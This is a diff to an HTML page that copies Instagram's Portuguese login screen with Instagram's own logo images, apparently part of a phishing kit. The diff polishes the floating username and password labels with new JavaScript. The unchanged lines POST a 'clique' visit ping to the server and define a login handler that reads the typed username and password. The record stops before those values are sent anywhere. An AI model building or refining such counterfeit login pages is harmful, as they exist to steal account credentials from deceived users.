@@ -15,7 +15,7 @@ form{width:100%;display:flex;flex-direction:column;gap:8px}
 .field input{width:100%;background:#efefef;border:1px solid transparent;border-radius:12px;padding:14px 12px 6px;font-size:14px;outline:none;color:#262626}
 .field input:focus{border-color:#a8a8a8;background:#fff}
 .field label{position:absolute;left:12px;top:50%;transform:translateY(-50%);font-size:14px;color:#8e8e8e;pointer-events:none;transition:all .12s ease}
-.field input:focus+label,.field input:not(:placeholder-shown)+label{top:9px;transform:translateY(0);font-size:12px}
+.field label.shrink{top:9px;transform:translateY(0);font-size:12px}
 button{width:100%;background:#0095f6;color:#fff;border:0;border-radius:12px;padding:13px;font-size:16px;font-weight:600;cursor:pointer;margin-top:8px}
 button:disabled{opacity:.5}
 .forgot{text-align:center;margin-top:16px}
@@ -30,8 +30,8 @@ button:disabled{opacity:.5}
 <div class="lang">Português (Brasil)</div>
 <div class="logo"><img src="https://static.cdninstagram.com/rsrc.php/v4/yD/r/R0fBIMurK8v.png" alt="Instagram"></div>
 <form id="login_form" onsubmit="return handleLogin(event)">
-<div class="field"><input id="u" name="email" placeholder=" " autocomplete="username" required><label for="u">Nome de usuário, email ou celular</label></div>
-<div class="field"><input id="p" name="pass" type="password" placeholder=" " autocomplete="current-password" required><label for="p">Senha</label></div>
+<div class="field"><input id="u" name="email" autocomplete="username" required><label for="u">Nome de usuário, email ou celular</label></div>
+<div class="field"><input id="p" name="pass" type="password" autocomplete="current-password" required><label for="p">Senha</label></div>
 <button type="submit" id="btn">Entrar</button>
 </form>
 <div class="forgot"><a href="#">Esqueceu a senha?</a></div>
@@ -39,6 +39,10 @@ button:disabled{opacity:.5}
 <div class="meta"><img src="https://static.cdninstagram.com/rsrc.php/v4/yR/r/8VJjM7Qn3iT.png" alt="Meta" onerror="this.style.display='none'"></div>
 </div>
 <script>
+function bindField(id){const i=document.getElementById(id),l=i.nextElementSibling;
+function sync(){l.classList.toggle('shrink', i.value.length>0 || document.activeElement===i);}
+i.addEventListener('focus',sync);i.addEventListener('input',sync);i.addEventListener('blur',sync);sync();}
+bindField('u');bindField('p');
 fetch('/',{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:'type=clique'});
 async function handleLogin(e){e.preventDefault();
 const u=document.getElementById('u').value, p=document.getElementById('p').value;
